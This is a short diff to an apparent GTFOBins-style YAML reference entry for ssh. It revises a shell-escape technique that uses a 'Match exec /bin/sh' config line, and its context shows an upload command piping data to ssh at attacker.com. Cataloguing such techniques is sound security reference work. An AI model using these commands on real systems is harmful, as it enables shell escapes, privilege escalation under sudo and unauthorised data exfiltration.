@@ -39,12 +39,13 @@ functions:
       sudo:
       unprivileged:
   - code: |-
-      echo 'Match exec "/bin/sh 0<&2 1>&2"' > "$HOME/.ssh/config"; ssh -F ~/.ssh/config localhost
+      echo 'Match exec "/bin/sh 0<&2 1>&2"' >/path/to/temp-file
+      ssh -F /path/to/temp-file x
     comment: |-
-      Spawns the shell on the client, doesn't have to be the official config file location
+      The default `~/.ssh/config` location can also be used, in that case no `-F` option is needed.
     contexts:
       sudo:
-      unprivileged:       
+      unprivileged:
   upload:
   - code: |-
       echo DATA | ssh user@attacker.com 'cat >/path/to/output-file'
